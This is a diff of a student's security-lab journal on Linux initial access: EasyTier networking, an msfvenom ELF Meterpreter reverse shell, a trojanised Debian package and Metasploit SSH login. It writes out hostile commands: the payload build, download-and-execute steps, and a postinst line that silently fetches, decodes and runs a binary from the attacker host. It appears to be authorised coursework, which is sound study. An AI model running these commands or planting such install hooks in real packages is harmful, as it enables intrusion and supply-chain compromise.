@@ -8,84 +8,153 @@ This lab focuses on three Linux initial-access methods: executing an ELF Meterpr
 
 ## Lab Environment
 
-| Component | Configuration |
+| Component | Verified configuration |
 | --- | --- |
-| Attacker / C2 | Kali Linux |
-| Linux target | Assigned `ws-XX` container — `[RECORD HOSTNAME]` |
-| Private networking | EasyTier |
-| Example Kali EasyTier IP | `192.168.77.60` — verify before using |
-| Example lab server IP | `192.168.77.50` — verify before using |
-| C2 listening port | `<C2_PORT>` — select an unused port and use it consistently |
-| Tools | OpenSSH, EasyTier, `msfvenom`, Metasploit, Python HTTP server, `dpkg-deb` |
+| Course Linux container | `ws-13`, logged in as `tcarpenter` from my Windows desktop |
+| Course container's EasyTier address | `192.168.77.50/24` (`tun0`) |
+| Course container's local address | `192.168.200.23/24` |
+| Kali VM (attacker/C2) | `champuser@kali` |
+| Kali's regular interface | `eth0` — `10.0.17.44/24` |
+| Kali's EasyTier interface | `tun0` — `192.168.77.60/24` |
+| Additional EasyTier peers | `192.168.77.1` and `192.168.77.80` (`ws-13-web-lab1`) |
+| EasyTier network | `ws-13` — instructor-provided configuration |
+| Tools | EasyTier, OpenSSH, Metasploit, `msfvenom`, Python HTTP server, `dpkg-deb` |
+
+**Network note:** My Kali VM and course container are on different networks. I initially managed `ws-13` through SSH from my Windows desktop. EasyTier now provides a private connection between Kali (`192.168.77.60`) and `ws-13` (`192.168.77.50`). The successful ping visible in my Kali screenshot was to `192.168.3.250`, **not** `192.168.77.50`; a direct ping to the container's EasyTier address is still the recommended final check.
+
+**Lab status:** Phase 1 EasyTier configuration is working based on the peer and interface output. Phases 2–5 are in progress. Fill in the remaining results and insert screenshots after performing each task. Never paste the course EasyTier secret or the shared account password into a public GitHub page.
 
 ---
 
-## Phase 1 - Lab Connection and EasyTier
+## Phase 1 - Configuring EasyTier and Connecting Kali to the Course Container
 
-### 1. Connect to the assigned Linux container
+### 1. Access `ws-13` from my Windows desktop
 
-**What I did:** I connected to my assigned container using the lab-provided SSH address, port, and course account. I verified its hostname and current user before changing any settings.
+**What I did:** Since Kali cannot directly reach the course's original SSH network, I used my Windows desktop to access my assigned Linux container. Once logged in, I confirmed I was working on `ws-13` as `tcarpenter`.
 
-```bash
-ssh -p <SSH_PORT> <USERNAME>@<LAB_HOST>
-hostname
-id
+```powershell
+# Run on WINDOWS DESKTOP: use the assigned course SSH host and port
+ssh -p <COURSE_SSH_PORT> tcarpenter@<COURSE_SSH_HOST>
 ```
 
-**Screenshot 1 — Initial login:** `[INSERT: SSH login showing hostname and id]`
+```bash
+# Run INSIDE the ws-13 SSH session
+hostname
+whoami
+ip -br addr
+```
 
-### 2. Install and check EasyTier
+**Observed:** The course container was `ws-13`. Its existing interface list included `tun0` with `192.168.77.50/24` and `eth0@if284` with `192.168.200.23/24`.
 
-**What I did:** I installed EasyTier on the assigned Linux container using the installation command provided in the lab instructions.
+**Screenshot 1 — Initial access:** `[INSERT: Windows SSH session showing ws-13 and IP addresses]`
+
+### 2. Check EasyTier on `ws-13` before installing anything
+
+**What I did:** I initially attempted the EasyTier install command given in the instructions:
 
 ```bash
 curl -fsSL 'https://github.com/EasyTier/EasyTier/blob/main/script/install.sh?raw=true' | sudo bash -s install
 ```
 
-Before changing the service, I checked its installed unit names. This avoids assuming that `easytier@default.service` or `easytier@.service` is the active unit.
+The installer responded that EasyTier **already existed** in `/opt/easytier`, so I checked the installed systemd service instead of trying to reinstall it.
 
 ```bash
 systemctl list-unit-files | grep -i easytier
 systemctl list-units --all | grep -i easytier
+sudo systemctl status easytier.service --no-pager
+sudo /opt/easytier/easytier-cli peer
+ip -br addr
 ```
 
-For an existing `easytier@.service` unit, I can stop or disable the running **instance** shown in the output. The old instructions included `systemctl remove`, but that is not a valid systemctl command. Removing the old unit *file*, if necessary, is a separate filesystem operation and should only be done after verifying its path.
+**Observed:** `easytier.service` was already **enabled and active (running)** on `ws-13`. The peer list showed the container at `192.168.77.50`, an additional peer at `192.168.77.1`, and `ws-13-web-lab1` at `192.168.77.80`. I did **not** replace the working service file on the container.
 
-**What I did next:** I downloaded the service file assigned to me in the course instructions, verified its local filename, and installed it as `easytier.service`.
+**Screenshot 2 — Existing EasyTier service:** `[INSERT: ws-13 systemctl status and peer list]`
+
+### 3. Diagnose the existing EasyTier installation on Kali
+
+**What I did:** On the Kali VM, I checked the installed EasyTier units, interfaces, and configuration.
 
 ```bash
-ls -l *easytier*.service
-sudo cp <DOWNLOADED_SERVICE_FILE>.service /etc/systemd/system/easytier.service
+systemctl list-units --all | grep -i easytier
+sudo systemctl status easytier@default.service --no-pager
+sudo systemctl cat easytier@default.service
+sudo cat /opt/easytier/config/default.conf
+sudo /opt/easytier/easytier-cli peer
+ip -br addr
+ip route
+ping -c 4 1.1.1.1
+```
+
+**Observed:** Kali's `easytier@default.service` was running, but its configuration used `network_name = "default"` and `network_secret = "default"`, with only a generic public peer. The EasyTier peer list showed Kali alone, and there was no EasyTier `tun0` address. Kali's normal network interface was `eth0` at `10.0.17.44/24`, and its internet connection worked. This confirmed that the problem was the VPN configuration, not Kali's general connectivity.
+
+**Screenshot 3 — Kali before the fix:** `[INSERT: service status, default configuration (redact secrets), and peer list showing only Kali]`
+
+### 4. Replace Kali's default service with the instructor-provided configuration
+
+**What I did:** I downloaded the assigned `bran-james-easytier.service` file from the instructor and placed it in my Kali `~/Downloads` directory. The file configures the `ws-13` network and assigns `192.168.77.60` to Kali. I kept its private network secret out of this public journal.
+
+```bash
+# Run on KALI
+cd ~/Downloads
+ls -l bran-james-easytier.service
+sudo cp /opt/easytier/config/default.conf /opt/easytier/config/default.conf.bak
+sudo systemctl stop easytier@default.service
+sudo systemctl disable easytier@default.service
+sudo cp bran-james-easytier.service /etc/systemd/system/easytier.service
+sudo chmod 644 /etc/systemd/system/easytier.service
 sudo systemctl daemon-reload
 sudo systemctl enable easytier.service
 sudo systemctl start easytier.service
 sudo systemctl status easytier.service --no-pager
 ```
 
-If `enable` or `start` fails, I will check the exact error rather than repeating the command:
+**Important:** I did not run `systemctl remove`, since it is **not a valid systemctl subcommand**. I also did not delete the existing `easytier@.service` unit or alter the working service on `ws-13`. The downloaded file's location must match the actual directory used on Kali.
+
+**Screenshot 4 — Kali service replacement:** `[INSERT: the new easytier.service status, without showing the network secret]`
+
+### 5. Verify the new EasyTier connection
+
+**What I did:** After restarting Kali's EasyTier service with the instructor-provided file, I checked the peer list and IP addresses.
 
 ```bash
-sudo journalctl -u easytier.service -n 50 --no-pager
-```
-
-**What this shows:** EasyTier places my container and Kali machine on the same private lab network. I verified the peer list and connected IP addresses rather than assuming the example addresses are my own.
-
-```bash
-sudo easytier-cli peer
+# Run on KALI
+sudo /opt/easytier/easytier-cli peer
 ip -br addr
 ```
 
-**Screenshot 2 — EasyTier peers:** `[INSERT: systemctl status and peer table showing the expected lab devices]`
+**Observed:** Kali now had `192.168.77.60/24` on `tun0`. The peer table showed:
 
-### 3. Check SSH on Kali
+| EasyTier IP | Hostname shown | Connection |
+| --- | --- | --- |
+| `192.168.77.60/24` | `kali` | Local |
+| `192.168.77.1/24` | `ws-13` | p2p, TCP |
+| `192.168.77.50/24` | `ws-13` | relay |
+| `192.168.77.80/24` | `ws-13-web-lab1` | p2p, UDP |
 
-**What I did:** I checked whether an SSH server was available on Kali.
+All three remote peer rows displayed **0.0% loss**. This verifies that Kali has joined the course EasyTier overlay. The `UNKNOWN` label on `tun0` does not, by itself, mean the tunnel has failed.
+
+I also pinged `192.168.3.250` successfully, but that is **not** the EasyTier IP of the course container. To verify target reachability directly, the correct test is:
+
+```bash
+ping -c 4 192.168.77.50
+nc -vz 192.168.77.50 22
+```
+
+The `nc` command checks TCP port 22 only; it should not be confused with the external SSH port used from Windows. Record whether port 22 is open on the EasyTier interface before proceeding.
+
+**Screenshot 5 — EasyTier connected:** `[INSERT: verified Kali peer table and tun0 address]`
+
+**Screenshot 6 — Direct reachability:** `[INSERT: ping to 192.168.77.50 and optional TCP port check, after running]`
+
+### 6. Check the SSH server on Kali
+
+**What I did:** The instructor also requires checking that Kali has an SSH server. This is separate from the SSH client I used on Windows.
 
 ```bash
 ps -ef | grep '[s]shd'
 ```
 
-If missing, the course instructions provide:
+If the server is not installed or active:
 
 ```bash
 sudo apt update
@@ -95,14 +164,9 @@ sudo systemctl start ssh
 sudo systemctl status ssh --no-pager
 ```
 
-Finally, I checked connectivity to the assigned container over EasyTier:
+**Result:** `[RECORD KALI SSH SERVICE STATUS]`
 
-```bash
-ping -c 3 <TARGET_EASYTIER_IP>
-nc -vz <TARGET_EASYTIER_IP> <SSH_PORT>
-```
-
-**Screenshot 3 — Network verification:** `[INSERT: Kali and target connectivity, or SSH service status]`
+**Phase 1 outcome:** EasyTier is now configured on Kali using the correct course network and peers. The container's existing EasyTier service was left intact.
 
 ---
 
@@ -110,10 +174,10 @@ nc -vz <TARGET_EASYTIER_IP> <SSH_PORT>
 
 ### 1. Generate the ELF file
 
-**What I did:** I used `msfvenom` on Kali to generate a Linux x64 Meterpreter reverse TCP executable. The format is `elf` rather than the `exe` format used in earlier Windows exercises.
+**Procedure (not yet completed):** I will use `msfvenom` on Kali to generate a Linux x64 Meterpreter reverse TCP executable. The format is `elf` rather than the `exe` format used in earlier Windows exercises.
 
 ```bash
-msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=<KALI_EASYTIER_IP> LPORT=<C2_PORT> -f elf -o backdoor
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=192.168.77.60 LPORT=<C2_PORT> -f elf -o backdoor
 file backdoor
 ls -lh backdoor
 ```
@@ -126,17 +190,17 @@ ls -lh backdoor
 | `-f elf` | Linux executable output format |
 | `-o backdoor` | Output file |
 
-**Screenshot 4 — Payload creation:** `[INSERT: msfvenom output and file identification]`
+**Screenshot 7 — Payload creation:** `[INSERT: msfvenom output and file identification]`
 
 ### 2. Configure the listener and serve the file
 
-**What I did:** I started a Metasploit handler on Kali using the same payload, IP, and port selected when generating the ELF file. The following commands are run at the `msf6 >` prompt, **not** in the Linux shell.
+**Procedure (not yet completed):** Start a Metasploit handler on Kali using the same payload, IP, and port selected when generating the ELF file. The following commands are run at the `msf6 >` prompt, **not** in the Linux shell.
 
 ```text
 msfconsole
 use exploit/multi/handler
 set PAYLOAD linux/x64/meterpreter/reverse_tcp
-set LHOST <KALI_EASYTIER_IP>
+set LHOST 192.168.77.60
 set LPORT <C2_PORT>
 show options
 run
@@ -152,7 +216,7 @@ python3 -m http.server 8000 --bind 0.0.0.0
 On **my assigned container only**, I downloaded and executed the test file:
 
 ```bash
-curl -f http://<KALI_EASYTIER_IP>:8000/backdoor -o /tmp/backdoor
+curl -f http://192.168.77.60:8000/backdoor -o /tmp/backdoor
 chmod +x /tmp/backdoor
 /tmp/backdoor
 ```
@@ -163,7 +227,7 @@ If the callback does not arrive, I will first confirm connectivity and that the 
 
 ### 3. Verify Meterpreter access
 
-**What I did:** The assignment requires showing `hostname` running through the Metasploit session. After connecting, I can open a system shell from Meterpreter, run `hostname`, and return to Meterpreter.
+**Evidence required:** The assignment requires showing `hostname` running through the Metasploit session. After connecting, I can open a system shell from Meterpreter, run `hostname`, and return to Meterpreter.
 
 ```text
 meterpreter > shell
@@ -173,11 +237,11 @@ $ exit
 
 **Result:** `[RECORD THE ACTUAL HOSTNAME AND SESSION STATUS]`
 
-**Screenshot 5 — REQUIRED, hostname:** `[INSERT: open Metasploit session and hostname output from target]`
+**Screenshot 8 — REQUIRED, hostname:** `[INSERT: open Metasploit session and hostname output from target]`
 
 ### 4. Test six enumeration commands
 
-**What I did:** I tested six Meterpreter commands to see which Windows commands also work in my Linux session. The table below lists proposed commands; I will only mark results after testing them.
+**To complete:** Test six Meterpreter commands to see which Windows commands also work in my Linux session. The table below lists proposed commands; I will only mark results after testing them.
 
 | Meterpreter command | Worked on Linux? | What happened |
 | --- | --- | --- |
@@ -190,7 +254,7 @@ $ exit
 
 **What this demonstrates:** Meterpreter features differ by payload and operating system. I will record actual errors or limitations rather than assuming Linux supports every Windows command.
 
-**Screenshot 6 — Enumeration:** `[INSERT: tested Meterpreter commands and their output]`
+**Screenshot 9 — Enumeration:** `[INSERT: tested Meterpreter commands and their output]`
 
 ---
 
@@ -198,7 +262,7 @@ $ exit
 
 ### 1. Obtain and extract a legitimate package
 
-**What I did:** I obtained a legitimate `.deb` package from its project's download source. The instructor uses `waveterm-linux-amd64-0.14.5.deb` as an example; the filename below must match the file I actually downloaded.
+**To complete:** Obtain a legitimate `.deb` package from its project's download source. The instructor uses `waveterm-linux-amd64-0.14.5.deb` as an example; the filename below must match the file I actually downloaded.
 
 ```bash
 ls -lh *.deb
@@ -210,11 +274,11 @@ ls -la
 
 **What this shows:** `dpkg-deb -R` extracts package content and control files. The `DEBIAN` directory may contain maintainer scripts such as `postinst`, which can run during installation. `postinst` is not guaranteed to be present in every package.
 
-**Screenshot 7 — Extraction:** `[INSERT: package metadata and DEBIAN directory contents]`
+**Screenshot 10 — Extraction:** `[INSERT: package metadata and DEBIAN directory contents]`
 
 ### 2. Inspect the `postinst` script
 
-**What I did:** I checked whether the package already had a post-installation script and opened it for examination.
+**To complete:** Check whether the package has a post-installation script and opened it for examination.
 
 ```bash
 ls -l postinst
@@ -223,11 +287,11 @@ nano postinst
 
 **What this demonstrates:** Debian packages can run installation-time scripts, often with administrative privileges when installed with `sudo dpkg -i`. The course exercise modifies this step so a laboratory callback runs during installation. The actual added line and the results must be documented after testing; an empty or missing `postinst` requires creating a correctly formatted, executable shell script rather than assuming a script exists.
 
-**Screenshot 8 — Installation script:** `[INSERT: DEBIAN/postinst showing the actual changes made in the lab]`
+**Screenshot 11 — Installation script:** `[INSERT: DEBIAN/postinst showing the actual changes made in the lab]`
 
 ### 3. Stage the lab file and prepare the package
 
-**What I did:** The instructor's example stages an encoded version of the Linux ELF file from Kali. Encoding changes how it is transferred, not what the executable does. The command below is run on Kali from the directory containing the previously generated `backdoor` file.
+**To complete:** The instructor's example stages an encoded version of the Linux ELF file from Kali. Encoding changes how it is transferred, not what the executable does. The command below is run on Kali from the directory containing the previously generated `backdoor` file.
 
 ```bash
 base64 backdoor > y.b
@@ -237,10 +301,10 @@ python3 -m http.server 4000 --bind 0.0.0.0
 The original lab instructions use a command in `postinst` that retrieves and decodes `y.b` into `/dev/shm/runrun` and runs it. For the course-controlled test, the command is:
 
 ```bash
-curl -fsS http://<KALI_EASYTIER_IP>:4000/y.b 2>/dev/null | base64 -d > /dev/shm/runrun 2>/dev/null && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 &
+curl -fsS http://192.168.77.60:4000/y.b 2>/dev/null | base64 -d > /dev/shm/runrun 2>/dev/null && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 &
 ```
 
-I must replace `<KALI_EASYTIER_IP>` before inserting it. I will place the command **before any final `exit 0`** in the existing `postinst` script so it is not skipped. If the package has no `postinst`, I must create a valid shell script beginning with `#!/bin/sh`, then make it executable:
+I must replace `192.168.77.60` before inserting it. I will place the command **before any final `exit 0`** in the existing `postinst` script so it is not skipped. If the package has no `postinst`, I must create a valid shell script beginning with `#!/bin/sh`, then make it executable:
 
 ```bash
 chmod 755 postinst
@@ -253,7 +317,7 @@ I will confirm that my target can reach the HTTP server and inspect the actual f
 
 ### 4. Back up and rebuild the package
 
-**What I did:** After saving my modified installation script, I returned to the parent directory, preserved the original package, rebuilt the modified version, and checked its metadata.
+**To complete:** After saving the modified installation script, I returned to the parent directory, preserved the original package, rebuilt the modified version, and checked its metadata.
 
 ```bash
 cd ../..
@@ -265,11 +329,11 @@ dpkg-deb --ctrl-tarfile waveterm-linux-amd64-0.14.5.deb | tar -tvf -
 
 If the rebuilt package is named differently, I will use the actual generated filename for the install command.
 
-**Screenshot 9 — Rebuild:** `[INSERT: rebuilt package and metadata check]`
+**Screenshot 12 — Rebuild:** `[INSERT: rebuilt package and metadata check]`
 
 ### 5. Install and verify
 
-**What I did:** I tested the modified package on my assigned container while monitoring the C2 handler configured for the ELF payload. I used the actual rebuilt package filename:
+**To complete:** Test the modified package on my assigned container while monitoring the C2 handler configured for the ELF payload. I used the actual rebuilt package filename:
 
 ```bash
 sudo dpkg -i waveterm-linux-amd64-0.14.5.deb
@@ -277,15 +341,15 @@ sudo dpkg -i waveterm-linux-amd64-0.14.5.deb
 
 **Result:** `[RECORD WHETHER INSTALLATION COMPLETED, WHETHER A CALLBACK ARRIVED, AND ANY ERROR OUTPUT]`
 
-**Screenshot 10 — Package installation:** `[INSERT: dpkg installation output]`
+**Screenshot 13 — Package installation:** `[INSERT: dpkg installation output]`
 
-**Screenshot 11 — C2 result:** `[INSERT: actual callback/session result]`
+**Screenshot 14 — C2 result:** `[INSERT: actual callback/session result]`
 
 **Required video evidence:** `[INSERT LINK TO VIDEO SHOWING THE .deb INSTALLATION AND C2 CALLBACK]`
 
 ### 6. Clean up the test file
 
-**What I did:** I removed the temporary test executable from the memory-backed filesystem after testing.
+**To complete:** Remove the temporary test executable from the memory-backed filesystem after testing.
 
 ```bash
 sudo rm -f /dev/shm/runrun
@@ -297,24 +361,24 @@ sudo rm -f /dev/shm/runrun
 
 ### 1. Identify the assigned SSH service
 
-**What I did:** I verified that the SSH port of my assigned container was reachable from Kali before testing the course-authorized credentials.
+**To complete:** Verify that the SSH port of my assigned container was reachable from Kali before testing the course-authorized credentials.
 
 ```bash
-nc -vz <TARGET_EASYTIER_IP> <TARGET_SSH_PORT>
+nc -vz 192.168.77.50 22
 ```
 
 **What this shows:** A successful TCP connection means the SSH port is reachable; it does not prove that a username and password are valid.
 
 ### 2. Configure Metasploit's SSH login module
 
-**What I did:** I loaded the module and checked its options. All `use`, `set`, `show options`, and `run` lines below are entered **inside Metasploit**.
+**To complete:** Load the module and checked its options. All `use`, `set`, `show options`, and `run` lines below are entered **inside Metasploit**.
 
 ```text
 msfconsole
 use auxiliary/scanner/ssh/ssh_login
 show options
-set RHOSTS <TARGET_EASYTIER_IP>
-set RPORT <TARGET_SSH_PORT>
+set RHOSTS 192.168.77.50
+set RPORT 22
 set USERNAME <ASSIGNED_COURSE_USERNAME>
 set PASSWORD <COURSE_PASSWORD>
 show options
@@ -323,11 +387,11 @@ run
 
 I used only my assigned container and credentials provided for the course. I have not published the shared course password in this public wiki.
 
-**Screenshot 12 — SSH module:** `[INSERT: Metasploit module options; redact password if visible]`
+**Screenshot 15 — SSH module:** `[INSERT: Metasploit module options; redact password if visible]`
 
 ### 3. Check the session
 
-**What I did:** I checked whether Metasploit opened a session using the supplied SSH credentials.
+**To complete:** Check whether Metasploit opens a session using the supplied SSH credentials.
 
 ```text
 sessions
@@ -335,7 +399,7 @@ sessions
 
 **Result:** `[RECORD SESSION ID, TARGET, AND WHETHER AUTHENTICATION SUCCEEDED]`
 
-**Screenshot 13 — REQUIRED, sessions:** `[INSERT: Metasploit sessions output]`
+**Screenshot 16 — REQUIRED, sessions:** `[INSERT: Metasploit sessions output]`
 
 **What this demonstrates:** Initial access can result from valid credentials, even without exploiting a software vulnerability. This lab simulates that situation with an authorized account.
 
@@ -347,16 +411,16 @@ sessions
 
 | Requirement | Evidence | Result |
 | --- | --- | --- |
-| EasyTier peer connectivity | Screenshot 2 | `[PASS / NOT YET]` |
-| ELF Meterpreter session and `hostname` | Screenshot 5 | `[PASS / NOT YET]` |
-| Six Linux Meterpreter commands | Table and Screenshot 6 | `[PASS / NOT YET]` |
+| EasyTier peer connectivity | Screenshot 5 | `[PASS / NOT YET]` |
+| ELF Meterpreter session and `hostname` | Screenshot 8 | `[PASS / NOT YET]` |
+| Six Linux Meterpreter commands | Table and Screenshot 9 | `[PASS / NOT YET]` |
 | Debian package extract and rebuild | Screenshots 7–9 | `[PASS / NOT YET]` |
 | Debian package installation and callback | Screenshots 10–11 and video | `[PASS / NOT YET]` |
 | SSH login module and session | Screenshots 12–13 | `[PASS / NOT YET]` |
 
 ### Cleanup
 
-**What I did:** After testing, I removed temporary files, ended lab sessions, and restored the clean package where applicable. I checked running processes to confirm no unnecessary lab executables remained.
+**To complete:** After testing, remove temporary files, ended lab sessions, and restored the clean package where applicable. I checked running processes to confirm no unnecessary lab executables remained.
 
 ```bash
 rm -f /tmp/backdoor
@@ -373,7 +437,7 @@ sudo dpkg -i waveterm-clean.deb
 
 In Metasploit, I will stop only the listeners and sessions I created for this exercise rather than indiscriminately terminating unrelated sessions.
 
-**Screenshot 14 — Cleanup:** `[INSERT: cleanup and final verification, if required]`
+**Screenshot 17 — Cleanup:** `[INSERT: cleanup and final verification, if required]`
 
 ---
 
@@ -381,4 +445,4 @@ In Metasploit, I will stop only the listeners and sessions I created for this ex
 
 This lab explores three different routes to initial access on Linux. Generating an ELF payload highlights the difference between Linux and Windows executable formats and shows how a Meterpreter connection depends on correct network and handler settings. Examining and rebuilding a Debian package demonstrates why installation scripts must be treated as privileged code and why software distribution integrity matters. Finally, testing SSH credentials shows that a valid account can provide access without a software vulnerability.
 
-The main takeaway is that successful initial access depends on more than running a command: the target address, listening ports, operating-system format, file permissions, package behavior, and authentication settings all need to match the environment. I will finish this section with the real output and screenshots from my assigned container rather than reporting unverified results.
+The main takeaway will be that successful initial access depends on more than running a command: the target address, listening ports, operating-system format, file permissions, package behavior, and authentication settings all need to match the environment. I will finish this section with the real output and screenshots from my assigned container rather than reporting unverified results.
